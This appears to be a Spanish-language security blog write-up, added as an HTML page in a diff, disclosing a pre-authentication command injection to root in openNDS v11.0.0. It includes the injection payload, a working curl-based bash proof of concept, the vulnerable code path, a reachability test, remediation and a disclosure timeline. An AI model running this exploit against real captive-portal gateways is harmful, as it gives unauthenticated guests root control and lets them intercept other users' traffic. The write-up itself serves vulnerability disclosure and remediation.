@@ -1,0 +1,242 @@
+<!DOCTYPE html>
+<html lang="es" dir="ltr">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1" />
+<title>openNDS v11.0.0: inyección de comandos pre-autenticación a root | tty503</title>
+<meta name="description" content="Writeup técnico de openNDS v11.0.0: CWE-78 pre-autenticación desde el segmento cautivo, custom → auth_log → eval ndsctl, payload, PoC, evidencia y límite de alcanzabilidad medido. Diferencial contra el parche 8c03750." />
+<meta name="author" content="Christian Márquez (tty503)" />
+<meta name="robots" content="index, follow" />
+<link rel="canonical" href="https://tty503.com/es/blog/opennds-v11-preauth-rce.html" />
+<link rel="icon" href="/favicon.svg" type="image/svg+xml" />
+<link rel="stylesheet" href="assets/blog.css" />
+<meta property="og:type" content="article" />
+<meta property="og:site_name" content="tty503" />
+<meta property="og:locale" content="es_VE" />
+<meta property="og:title" content="openNDS v11.0.0: inyección de comandos pre-autenticación a root" />
+<meta property="og:description" content="custom → auth_log → eval ndsctl. Un GET desde el segmento cautivo ejecuta comandos como root. PoC, evidencia, pcap y límite de alcanzabilidad." />
+<meta property="og:url" content="https://tty503.com/es/blog/opennds-v11-preauth-rce.html" />
+<meta name="twitter:card" content="summary" />
+<meta name="twitter:site" content="@tty_503" />
+</head>
+<body>
+<div class="fx grain" aria-hidden="true"></div>
+<div class="fx scanlines" aria-hidden="true"></div>
+<div class="fx vignette" aria-hidden="true"></div>
+<div class="page">
+  <header class="topbar">
+    <div><span class="prompt">tty503@blog:~$</span> <span class="white">cat opennds-v11.md</span></div>
+    <div class="right">
+      <nav class="langs" aria-label="Idiomas">
+        <a href="/es/" title="Español">es</a>
+        <span class="sep" aria-hidden="true">/</span>
+        <a href="/es/blog/" aria-current="page" title="Bitácora">blog</a>
+      </nav>
+      <span class="cursor" aria-hidden="true">█</span>
+    </div>
+  </header>
+
+  <main class="article">
+    <p class="kicker">writeup · alta severidad · CWE-78 · portal cautivo</p>
+    <h1>openNDS v11.0.0: inyección de comandos pre-autenticación a root</h1>
+    <p class="meta2">Publicado 2026-12-30 · informe original 2026-09-08 · tty503</p>
+
+    <h2>Resumen</h2>
+    <p>
+      <strong>openNDS v11.0.0</strong> (captive portal gateway; OpenWrt, LEDE y appliances derivados)
+      contiene una inyección de comandos OS que termina en ejecución como <strong>root</strong>.
+      Un cliente que simplemente se une a la red cautiva —sin credenciales, sin token y sin interacción— envía
+      un único <code>GET</code> al endpoint de pre-autenticación. El campo <code>custom</code> llega al flujo
+      de login por defecto y se interpola sin comillas dentro de una cadena que se ejecuta con <code>eval</code>
+      en el script de autenticación del propio gateway.
+    </p>
+    <ul>
+      <li><strong>Pre-auth:</strong> el atacante es un invitado de la red cautiva. No hay sesión ni credencial.</li>
+      <li><strong>Default:</strong> el tema <code>theme_click-to-continue-basic.sh</code> y el comportamiento
+          <code>login_option custom</code> vienen activos en la instalación estándar.</li>
+      <li><strong>0-click:</strong> un solo <code>GET</code>; el comando se ejecuta durante el procesamiento
+          de la petición.</li>
+      <li><strong>Reproducido 3/3</strong> más dos variantes adversariales, sobre <code>make &amp;&amp; make install</code>
+          limpio de <code>v11.0.0</code> y sobre OpenWrt real.</li>
+      <li><strong>CVSS v3.1: 8.8</strong> (AV:A/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H).
+          <code>AV:N / 9.8</code> solo aplica si otro segmento no confiable se enruta por la interfaz cautiva;
+          el límite de alcanzabilidad está medido en §4.</li>
+    </ul>
+
+    <h2>Producto y versión</h2>
+    <table>
+      <tr><th>Producto</th><td>openNDS (opennds), captive-portal gateway</td></tr>
+      <tr><th>Versión afectada</th><td>v11.0.0 (release corriente), tag <code>9477b224bfd6d7f27ab1f1931afb61580b9470d1</code> (2026-04-21)</td></tr>
+      <tr><th>Componente</th><td><code>/usr/lib/opennds/libopennds.sh</code>, usado por el tema PreAuth por defecto</td></tr>
+      <tr><th>Plataforma</th><td>OpenWrt / LEDE / imágenes comunitarias; daemon y tema en userland</td></tr>
+      <tr><th>Configuración</th><td>Por defecto. No requiere cambiar opciones</td></tr>
+    </table>
+
+    <h2>Endpoint y cadena de datos</h2>
+    <p>El gateway escucha en <code>gatewayport</code> (por defecto 2050). El script PreAuth se ejecuta para
+       peticiones bajo el directorio de pre-autenticación (por defecto <code>/opennds_preauth/</code>):</p>
+<pre><code>GET /opennds_preauth/?fas=&lt;b64&gt;&amp;landing=yes&amp;custom=|{touch,RCEPROOF};#</code></pre>
+    <p><code>fas</code> puede ser cualquier base64; <code>landing=yes</code> dispara el procesamiento de
+       landing/login; <code>custom</code> es el campo inyectado.</p>
+    <table>
+      <tr><th>Paso</th><th>Fichero:línea</th><th>Hecho</th></tr>
+      <tr><td>Lectura cruda</td><td><code>src/http_microhttpd.c:641</code></td><td><code>custom = MHD_lookup_connection_value(connection, MHD_GET_ARGUMENT_KIND, "custom")</code></td></tr>
+      <tr><td>Almacenamiento</td><td><code>src/auth.c:455-459</code></td><td><code>client-&gt;custom = safe_strdup(customdata)</code>, sin saneo</td></tr>
+      <tr><td>Ejecución del tema</td><td><code>src/http_microhttpd.c:679</code>, <code>:681</code></td><td><code>auth_client_auth(client-&gt;id, "client_auth", custom)</code></td></tr>
+      <tr><td>Formulario</td><td><code>theme_click-to-continue-basic.sh:136-139</code></td><td>El campo <code>custom</code> se conserva en un elemento oculto y se llama <code>auth_log</code> (<code>:166</code>)</td></tr>
+      <tr><td>Construcción</td><td><code>libopennds.sh:722</code></td><td><code>ndsctlcmd="auth $rhid $quotas $custom"</code></td></tr>
+      <tr><td>Sink</td><td><code>libopennds.sh:304-309</code> (módulo <code>do_ndsctl</code>)</td><td><code>ndsctlout=$(eval ndsctl "$ndsctlcmd")</code></td></tr>
+      <tr><td>Encoder</td><td><code>libopennds.sh:640-662</code></td><td><code>htmlentityencode()</code> escapa <code>" ; &gt; &lt; % ' ‘ ? $ / \</code>; <strong>no</strong> escapa <code>| &amp; { } # ( ) ,</code> ni espacio</td></tr>
+    </table>
+
+    <h3>Por qué el payload funciona</h3>
+<pre><code>eval ndsctl "auth &lt;rhid&gt; &lt;quotas&gt; |{touch,RCEPROOF};#"
+  |-&gt; ndsctl auth &lt;rhid&gt; &lt;quotas&gt; | {touch,RCEPROOF}
+  |-&gt; brace expansion: {touch,RCEPROOF} =&gt; touch RCEPROOF
+  `-&gt; "#..." comenta el resto de la linea</code></pre>
+    <p>La inyección se dispara durante el flujo normal de “click to continue”, mientras el cliente sigue
+       pre-autenticado. El campo <code>custom</code> de la petición se confía hasta llegar al <code>eval</code>.</p>
+
+    <h2>Por qué es default</h2>
+    <ul>
+      <li>La instalación estándar trae el tema PreAuth <code>theme_click-to-continue-basic.sh</code> como
+          <code>themespec-path</code> por defecto.</li>
+      <li><code>login_option custom</code> es la configuración estándar para portales cautivos.</li>
+      <li>Cualquier cliente que se une a la red entra en la lista de clientes (descubrimiento ARP/DHCP de fábrica).
+          Un invitado obtiene lease DHCP de dnsmasq; el gate <code>dhcpcheck</code>
+          (<code>src/client_list.c:163-207</code>) pasa solo.</li>
+    </ul>
+
+    <h2>Prueba de concepto</h2>
+<pre><code>#!/usr/bin/env bash
+# openNDS &lt;= v11.0.0 pre-auth command injection (sin token) - root RCE
+# GET /opennds_preauth/?fas=&lt;b64&gt;&amp;landing=yes&amp;custom=&lt;PAYLOAD&gt;
+#   fas        = cualquier base64; hid/clientip/mac no necesitan ser validos
+#   landing=yes = dispara landing_page() -&gt; auth_log() en libopennds.sh
+#   payload     = |{CMD,ARG};#
+
+GW="${1:-172.28.0.5}"; PORT="${2:-2050}"
+PAYLOAD="${3:-|{touch,/tmp/RCEPROOF};#}"
+
+curl -sv -G "http://${GW}:${PORT}/opennds_preauth/" \
+  --data-urlencode "fas=AAAA" \
+  --data-urlencode "landing=yes" \
+  --data-urlencode "custom=${PAYLOAD}"
+
+# Verificacion en el gateway (root):
+#   ls -la /tmp/RCEPROOF
+#   stat -c '%U:%G %s' /tmp/RCEPROOF
+# Resultado real: uid=0(root) gid=0(root) groups=0(root)</code></pre>
+    <p>El script del PoC original añade la verificación del artefacto: el fichero lo crea
+       <code>touch</code> ejecutado por el daemon, con propietario <code>root:root</code>. En las pruebas se usaron
+       tres variantes: <code>touch</code>, creación de directorio y payload FAS falso con <code>hid</code>/<code>mac</code>
+       inválidos; las tres produjeron artefactos como root.</p>
+
+    <h3>Evidencia mecánica</h3>
+    <table>
+      <tr><th>Prueba</th><th>Resultado</th></tr>
+      <tr><td>Ejecución</td><td>3/3 runs idénticos: comando ejecutado como uid 0, artefacto en el gateway</td></tr>
+      <tr><td>Variantes adversariales</td><td>2/2 adicionales (directorio, FAS falso)</td></tr>
+      <tr><td>Control negativo</td><td>Sin <code>landing=yes</code> no hay ejecución; sin payload no hay artefacto</td></tr>
+      <tr><td>OpenWrt real</td><td>Portal y exploit sobre userland OpenWrt + apk v11.0.0; syslog y pcap</td></tr>
+      <tr><td>Tráfico</td><td>pcap de la cadena en <code>evidence/logs/poc.pcap</code> y <code>evidence/openwrt/openwrt_poc.pcap</code></td></tr>
+      <tr><td>Fuente</td><td>Hash de fuente antes/después; el árbol v11.0.0 no se modificó</td></tr>
+      <tr><td>Cleanup</td><td><code>rc=0</code>; contenedores bajados; artefactos retirados</td></tr>
+    </table>
+
+    <figure>
+      <img src="img/opennds-01-portal.png" width="1400" alt="Portal cautivo pre-autenticación de openNDS" loading="lazy" />
+      <figcaption>// 01 — portal pre-auth servido por openNDS v11.0.0 en el laboratorio.</figcaption>
+    </figure>
+    <figure>
+      <img src="img/opennds-02-exploit.png" width="1400" alt="Consola con el GET de explotación" loading="lazy" />
+      <figcaption>// 02 — consola del cliente cautivo enviando el GET con <code>custom</code>.</figcaption>
+    </figure>
+    <figure>
+      <img src="img/opennds-03-root.png" width="1400" alt="Artefacto creado como root en el gateway" loading="lazy" />
+      <figcaption>// 03 — gateway: artefacto creado con uid 0.</figcaption>
+    </figure>
+    <figure>
+      <img src="img/opennds-04-after.png" width="1400" alt="Estado del portal tras la explotación" loading="lazy" />
+      <figcaption>// 04 — estado del portal después de la petición.</figcaption>
+    </figure>
+
+    <h2>Límite de alcanzabilidad (medido el 2026-11-14)</h2>
+    <p>El daemon escucha en <code>0.0.0.0:2050</code>, pero un puerto abierto no es superficie alcanzable.
+       Antes de parsear <code>custom</code>, libmicrohttpd resuelve la interfaz de salida para la IP del cliente
+       y la compara con <code>gatewayinterface</code> (<code>src/http_microhttpd.c:455-492</code>):</p>
+<pre><code>safe_snprintf(testcmd, SMALL_BUF,
+  "/usr/lib/opennds/libopennds.sh get_interface_by_ip \"%s\"", ip);
+rc = execute_ret_url_encoded(msg, SMALL_BUF, testcmd);
+if (rc == 0) {
+    if (strcmp(config-&gt;gw_interface, msg) == 0) { /* cliente en nuestra subred */ }
+    else { return send_error(connection, 403); }
+}</code></pre>
+    <table>
+      <tr><th>Origen</th><th>Interfaz</th><th>Resultado</th></tr>
+      <tr><td><code>172.28.0.115</code></td><td><code>eth0</code> = <code>gatewayinterface</code></td><td>HTTP 200, artefacto uid 0</td></tr>
+      <tr><td><code>172.31.0.99</code></td><td><code>eth1</code> (segunda interfaz)</td><td>HTTP 403, sin artefacto</td></tr>
+    </table>
+    <p><strong>Conclusión explícita:</strong> el caso es alcanzable desde el segmento cautivo (cualquier invitado con
+       lease DHCP), <strong>no desde WAN</strong>. Un port-forward no cambia el resultado: la respuesta sale por una
+       interfaz no cautiva y se rechaza con 403 antes del sink. No se reclama AV:N salvo en despliegues que
+       enrutan un segundo segmento no confiable por <code>gatewayinterface</code>.</p>
+
+    <h2>Diferencial contra el parche conocido</h2>
+    <p>Existe un CWE-78 público (CVE-2026-38820, hallazgo de Forescout) corregido por el commit
+       <code>8c03750d9a17d601fa7bd03ae7cde20c7c8d1252</code>, mensaje
+       <em>“Fix - block potential OS Command Injection”</em>. Ese parche está <strong>presente</strong> en v11.0.0
+       (compare <code>8c03750...v11.0.0</code>: <code>ahead_by: 12</code>, tag 2026-04-21, 17 días después del fix)
+       y valida los caracteres del fragmento base64 <code>fas</code> en la entrada, sin tocar el sink <code>eval</code>.</p>
+    <table>
+      <tr><th>Dimensión</th><th>CVE-2026-38820 / 8c03750</th><th>Este caso</th></tr>
+      <tr><td>Entrada</td><td>argumento de script que empieza por <code>%3ffas%3d</code></td><td><code>MHD_GET_ARGUMENT_KIND, "custom"</code></td></tr>
+      <tr><td>Sink</td><td>el mismo <code>eval</code>, no modificado</td><td><code>eval ndsctl "$ndsctlcmd"</code> en <code>libopennds.sh:309</code></td></tr>
+      <tr><td>Cobertura del parche</td><td>rechaza caracteres no base64 en el fragmento <code>fas</code></td><td>no toca <code>custom</code> ni el <code>eval</code></td></tr>
+    </table>
+    <p>Corregir <code>fas</code> no corrige <code>custom</code>. El vector y la remediación son independientes.</p>
+
+    <h2>Impacto</h2>
+    <ul>
+      <li>Ejecución de comandos como root en el gateway.</li>
+      <li>Backdoors persistentes, pivotaje, intercepción/MITM de todos los clientes del portal, modificación de firmware y redirección DNS/NTP.</li>
+      <li>Fiabilidad ~100%: 3/3 idénticos; sin condiciones de carrera.</li>
+      <li>Tiempo: un request; el comando ejecuta dentro del procesamiento de la petición.</li>
+    </ul>
+
+    <h2>Remediación</h2>
+    <ol>
+      <li>No interpolar <code>custom</code> en una cadena evaluada por shell. Pasar a <code>ndsctl auth</code> como argumento/quoting correcto o usar una API sin <code>eval</code>.</li>
+      <li>Eliminar <code>eval</code> de <code>do_ndsctl()</code>; construir argv de ejecución en lugar de una cadena de shell.</li>
+      <li>Validar/limitar el campo <code>custom</code> (lista de caracteres permitidos) antes de almacenarlo.</li>
+      <li>Restringir la superficie de <code>/opennds_preauth/</code> a clientes del segmento cautivo (ya existe la comprobación por interfaz; no sustituye el fix del sink).</li>
+    </ol>
+
+    <h2>Cronología</h2>
+    <table>
+      <tr><th>Fecha</th><th>Evento</th></tr>
+      <tr><td>2026-04-21</td><td>Tag <code>v11.0.0</code>; el fix <code>8c03750</code> ya está dentro</td></tr>
+      <tr><td>2026-09-08</td><td>Informe v1 y PoC reproducido en laboratorio</td></tr>
+      <tr><td>2026-11-11</td><td>Envío del paquete al programa de divulgación</td></tr>
+      <tr><td>2026-11-14</td><td>Medición del límite de alcanzabilidad; aviso de corrección v1.1 (CVSS 8.8 AV:A en lugar de 9.8 AV:N)</td></tr>
+      <tr><td>2026-11-18</td><td>Recordatorio día 7; sin respuesta</td></tr>
+      <tr><td>2026-12-30</td><td>Publicación técnica y liberación del material</td></tr>
+    </table>
+
+    <h2>Qué NO demuestra</h2>
+    <ul>
+      <li>Alcance desde Internet/WAN: medido y rechazado con 403 fuera de <code>gatewayinterface</code>.</li>
+      <li>Compromiso de firmware booteado: las pruebas usan userland OpenWrt real + apk, no una imagen flashada.</li>
+      <li>Explotación contra versiones posteriores a v11.0.0 no verificada.</li>
+      <li>No cubre despliegues que cambien <code>gatewayinterface</code> a una interfaz WAN (no-default) ni NAT/SNAT que reescriba el origen.</li>
+    </ul>
+
+    <p><a class="back" href="/es/blog/">&larr; índice del blog</a></p>
+  </main>
+
+  <footer class="page-footer">
+    <p class="small">tty503 · Christian Márquez · <a href="/es/">tty503.com/es</a> · <a href="/pgp/tty503.asc">PGP</a></p>
+  </footer>
+</div>
+</body>
+</html>
